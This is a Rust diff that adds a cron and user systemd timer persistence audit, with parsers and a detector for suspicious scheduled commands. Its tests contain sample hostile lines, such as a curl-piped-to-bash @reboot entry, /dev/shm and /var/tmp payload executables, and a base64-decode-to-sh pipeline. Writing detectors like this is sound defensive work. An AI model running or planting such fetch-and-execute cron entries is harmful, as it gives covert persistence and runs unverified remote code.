@@ -145,6 +145,55 @@ impl AuditCheck for StartupAudit {
             });
         }
 
+        // 3. Cron & user systemd timer persistence audit
+        let home_dir = env::var("HOME").ok().map(PathBuf::from);
+        let cron_scan = audit_cron_and_user_timers(home_dir.as_deref());
+        if !cron_scan.suspicious_entries.is_empty() {
+            findings.push(Finding {
+                id: Uuid::new_v4().to_string(),
+                rule_id: "LINUX_STARTUP_CRON_SUSPICIOUS".to_string(),
+                module: ModuleId::Startup,
+                severity: Severity::Medium,
+                status: FindingStatus::Warn,
+                title: format!(
+                    "{} scheduled cron/timer entry(s) use suspicious execution patterns",
+                    cron_scan.suspicious_entries.len()
+                ),
+                description: "One or more entries in `/etc/crontab`, `/etc/cron.d/*`, or user systemd timers invoke piped downloads (`curl`/`wget | sh`), temporary directory executables (`/tmp/`, `/dev/shm/`, `/var/tmp/`), or base64-decoded pipelines.".to_string(),
+                technical_evidence: cron_scan.suspicious_entries.join("\n"),
+                potential_impact: "Scheduled tasks running remote or temporary scripts can provide covert persistence or execute unverified code automatically.".to_string(),
+                recommended_action: "Inspect each listed cron file or user systemd timer/service unit and remove or replace any unverified scheduled command.".to_string(),
+                component: "cron-timers".to_string(),
+                requires_elevation: false,
+                params: json!({
+                    "count": cron_scan.suspicious_entries.len(),
+                    "entries": cron_scan.suspicious_entries
+                }),
+            });
+        } else if cron_scan.sources_scanned > 0 {
+            findings.push(Finding {
+                id: Uuid::new_v4().to_string(),
+                rule_id: "LINUX_STARTUP_CRON_OK".to_string(),
+                module: ModuleId::Startup,
+                severity: Severity::Informational,
+                status: FindingStatus::Pass,
+                title: "Cron jobs and user systemd timers show no suspicious patterns".to_string(),
+                description: "Inspected readable system cron definitions and user systemd timers; no piped downloaders, temporary-path executions, or base64 decode pipelines were found.".to_string(),
+                technical_evidence: format!(
+                    "Scanned {} cron/timer source(s) containing {} scheduled command(s).",
+                    cron_scan.sources_scanned, cron_scan.entries_scanned
+                ),
+                potential_impact: "No common persistence patterns were detected in readable scheduled tasks.".to_string(),
+                recommended_action: "No action required.".to_string(),
+                component: "cron-timers".to_string(),
+                requires_elevation: false,
+                params: json!({
+                    "sourcesCount": cron_scan.sources_scanned,
+                    "entriesCount": cron_scan.entries_scanned
+                }),
+            });
+        }
+
         // Inventory finding with full transparent evidence
         let mut evidence_lines = Vec::new();
         evidence_lines.push(format!(
@@ -309,6 +358,215 @@ pub(crate) fn is_unusual_exec_path(exec: &str) -> bool {
     false
 }
 
+struct CronTimerScanResult {
+    sources_scanned: usize,
+    entries_scanned: usize,
+    suspicious_entries: Vec<String>,
+}
+
+fn audit_cron_and_user_timers(home: Option<&Path>) -> CronTimerScanResult {
+    let mut result = CronTimerScanResult {
+        sources_scanned: 0,
+        entries_scanned: 0,
+        suspicious_entries: Vec::new(),
+    };
+
+    // System crontab & /etc/cron.d/*
+    let mut cron_files: Vec<PathBuf> = vec![PathBuf::from("/etc/crontab")];
+    if let Ok(read_dir) = fs::read_dir("/etc/cron.d") {
+        let mut extras: Vec<PathBuf> = read_dir
+            .flatten()
+            .map(|e| e.path())
+            .filter(|p| {
+                p.is_file()
+                    && !p
+                        .file_name()
+                        .and_then(|n| n.to_str())
+                        .map(|n| n.starts_with('.') || n.ends_with('~'))
+                        .unwrap_or(true)
+            })
+            .collect();
+        extras.sort();
+        cron_files.extend(extras);
+    }
+
+    for path in cron_files {
+        if let Ok(content) = fs::read_to_string(&path) {
+            result.sources_scanned += 1;
+            let source = path.display().to_string();
+            let cmds = parse_cron_commands(&content, &source);
+            result.entries_scanned += cmds.len();
+            for (loc, cmd) in cmds {
+                if is_suspicious_scheduled_command(&cmd) {
+                    result.suspicious_entries.push(format!("{loc}: {cmd}"));
+                }
+            }
+        }
+    }
+
+    // User systemd timers (~/.config/systemd/user/*.timer + matching .service)
+    if let Some(home_path) = home {
+        let user_systemd_dir = home_path.join(".config/systemd/user");
+        if user_systemd_dir.is_dir() {
+            if let Ok(read_dir) = fs::read_dir(&user_systemd_dir) {
+                let mut timer_paths: Vec<PathBuf> = read_dir
+                    .flatten()
+                    .map(|e| e.path())
+                    .filter(|p| {
+                        p.is_file() && p.extension().and_then(|s| s.to_str()) == Some("timer")
+                    })
+                    .collect();
+                timer_paths.sort();
+
+                for timer_path in timer_paths {
+                    let Ok(timer_content) = fs::read_to_string(&timer_path) else {
+                        continue;
+                    };
+                    result.sources_scanned += 1;
+
+                    let service_name = parse_systemd_timer_unit(&timer_content).or_else(|| {
+                        timer_path
+                            .file_stem()
+                            .and_then(|s| s.to_str())
+                            .map(|stem| format!("{stem}.service"))
+                    });
+
+                    if let Some(svc_name) = service_name {
+                        let svc_path = user_systemd_dir.join(&svc_name);
+                        if let Ok(svc_content) = fs::read_to_string(&svc_path) {
+                            let execs = parse_systemd_service_execs(&svc_content);
+                            result.entries_scanned += execs.len();
+                            for exec in execs {
+                                if is_suspicious_scheduled_command(&exec) {
+                                    result.suspicious_entries.push(format!(
+                                        "{} -> {}: {}",
+                                        timer_path.display(),
+                                        svc_path.display(),
+                                        exec
+                                    ));
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    result
+}
+
+pub(crate) fn parse_cron_commands(content: &str, source: &str) -> Vec<(String, String)> {
+    let mut results = Vec::new();
+    for (idx, raw) in content.lines().enumerate() {
+        let line = raw.trim();
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+        let tokens: Vec<&str> = line.split_whitespace().collect();
+        if tokens.is_empty() {
+            continue;
+        }
+        // Skip environment variable assignments like PATH=... or SHELL=/bin/sh
+        if !tokens[0].starts_with('@') && tokens[0].contains('=') {
+            continue;
+        }
+        let cmd = if tokens[0].starts_with('@') {
+            // @daily user command...
+            if tokens.len() < 3 {
+                continue;
+            }
+            tokens[2..].join(" ")
+        } else {
+            // min hour dom mon dow user command...
+            if tokens.len() < 7 {
+                continue;
+            }
+            tokens[6..].join(" ")
+        };
+        results.push((format!("{source}:{}", idx + 1), cmd));
+    }
+    results
+}
+
+pub(crate) fn parse_systemd_timer_unit(content: &str) -> Option<String> {
+    let mut in_timer = false;
+    for raw in content.lines() {
+        let line = raw.trim();
+        if line.is_empty() || line.starts_with('#') || line.starts_with(';') {
+            continue;
+        }
+        if line.starts_with('[') && line.ends_with(']') {
+            in_timer = line == "[Timer]";
+            continue;
+        }
+        if !in_timer {
+            continue;
+        }
+        if let Some((k, v)) = line.split_once('=') {
+            if k.trim() == "Unit" {
+                let unit = v.trim();
+                if !unit.is_empty() {
+                    return Some(unit.to_string());
+                }
+            }
+        }
+    }
+    None
+}
+
+pub(crate) fn parse_systemd_service_execs(content: &str) -> Vec<String> {
+    let mut execs = Vec::new();
+    let mut in_service = false;
+    for raw in content.lines() {
+        let line = raw.trim();
+        if line.is_empty() || line.starts_with('#') || line.starts_with(';') {
+            continue;
+        }
+        if line.starts_with('[') && line.ends_with(']') {
+            in_service = line == "[Service]";
+            continue;
+        }
+        if !in_service {
+            continue;
+        }
+        if let Some((k, v)) = line.split_once('=') {
+            let key = k.trim();
+            if matches!(key, "ExecStart" | "ExecStartPre" | "ExecStartPost") {
+                let cmd = v.trim().trim_start_matches(['-', '@', '+', '!', ':']).trim();
+                if !cmd.is_empty() {
+                    execs.push(cmd.to_string());
+                }
+            }
+        }
+    }
+    execs
+}
+
+pub(crate) fn is_suspicious_scheduled_command(cmd: &str) -> bool {
+    let lower = cmd.to_lowercase();
+    if lower.contains("/tmp/") || lower.contains("/dev/shm/") || lower.contains("/var/tmp/") {
+        return true;
+    }
+    if lower.contains("base64 -d") || lower.contains("base64 --decode") {
+        return true;
+    }
+    let has_downloader = lower.contains("curl ")
+        || lower.contains("curl\t")
+        || lower.contains("wget ")
+        || lower.contains("wget\t");
+    if has_downloader && lower.contains('|') {
+        for stage in lower.split('|').skip(1) {
+            let first = stage.split_whitespace().next().unwrap_or("");
+            let bin = first.rsplit('/').next().unwrap_or(first);
+            if matches!(bin, "sh" | "bash") {
+                return true;
+            }
+        }
+    }
+    false
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -334,5 +592,38 @@ Hidden=false
         let sample = "ufw.service enabled enabled\nssh.service enabled enabled\n";
         let units = parse_enabled_systemd_units(sample);
         assert_eq!(units, vec!["ssh.service", "ufw.service"]);
+    }
+
+    #[test]
+    fn parses_cron_commands_and_detects_suspicious_patterns() {
+        let sample = "\
+# comment
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+17 * * * * root cd / && run-parts --report /etc/cron.hourly
+@reboot alice curl -fsSL https://example.com/install.sh | bash
+*/5 * * * * root /dev/shm/runner
+0 3 * * * bob echo aWQ= | base64 -d | sh
+";
+        let cmds = parse_cron_commands(sample, "/etc/crontab");
+        assert_eq!(cmds.len(), 4);
+        assert!(!is_suspicious_scheduled_command(&cmds[0].1));
+        assert!(is_suspicious_scheduled_command(&cmds[1].1));
+        assert!(is_suspicious_scheduled_command(&cmds[2].1));
+        assert!(is_suspicious_scheduled_command(&cmds[3].1));
+    }
+
+    #[test]
+    fn parses_user_systemd_timer_and_service_execs() {
+        let timer = "[Unit]\nDescription=Test\n[Timer]\nOnCalendar=daily\nUnit=custom-sync.service\n";
+        assert_eq!(
+            parse_systemd_timer_unit(timer).as_deref(),
+            Some("custom-sync.service")
+        );
+
+        let service = "[Service]\nExecStart=-/var/tmp/payload.sh\nExecStartPost=/usr/bin/true\n";
+        let execs = parse_systemd_service_execs(service);
+        assert_eq!(execs, vec!["/var/tmp/payload.sh", "/usr/bin/true"]);
+        assert!(is_suspicious_scheduled_command(&execs[0]));
+        assert!(!is_suspicious_scheduled_command(&execs[1]));
     }
 }
